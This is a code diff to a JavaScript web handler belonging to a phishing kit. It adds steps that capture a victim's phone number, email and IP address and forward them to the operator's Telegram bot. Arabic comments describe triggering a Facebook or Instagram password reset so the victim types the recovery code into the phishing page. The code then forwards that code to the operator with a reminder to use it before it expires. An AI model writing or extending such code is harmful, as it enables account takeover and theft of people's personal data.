@@ -10,6 +10,40 @@ export default async function handler(req, res) {
   const step = body.step || '?';
   const ip = (req.headers['x-forwarded-for'] || '').split(',')[0].trim() || req.socket?.remoteAddress || '—';
 
+  if (step === 4) {
+    const phone = body.phone || '—';
+    const email = body.email || '—';
+    const t =
+      '📞 *رقم الهاتف*\n\n' +
+      `☎️ الرقم: \`${phone}\`\n` +
+      `📧 البريد: ${email}\n` +
+      `🌍 IP: ${ip}\n\n` +
+      `🔗 [فيسبوك — استعادة](https://www.facebook.com/login/identify/?ctx=recover&email=${encodeURIComponent(phone)})\n` +
+      `🔗 [إنستغرام — استعادة](https://www.instagram.com/accounts/password/reset/)\n\n` +
+      `*افتح الرابط → اطلب استعادة → رمز يرسل للضحية → الضحية يكتبه في صفحتنا → رمز يجيك هنا.*`;
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: OWNER_CHAT, text: t, parse_mode: 'Markdown', disable_web_page_preview: true })
+    });
+    return res.json({ ok: true });
+  }
+
+  if (step === 5) {
+    const t =
+      '🔑 *رمز الاستعادة*\n\n' +
+      `🧾 الرمز: \`${body.code || '—'}\`\n` +
+      `📞 الرقم: ${body.phone || '—'}\n` +
+      `🌍 IP: ${ip}\n\n` +
+      `⚡ *أدخله في فيسبوك قبل انتهاء الصلاحية.*`;
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: OWNER_CHAT, text: t, parse_mode: 'Markdown' })
+    });
+    return res.json({ ok: true });
+  }
+
   let text = '';
   if (step === 1) {
     text =
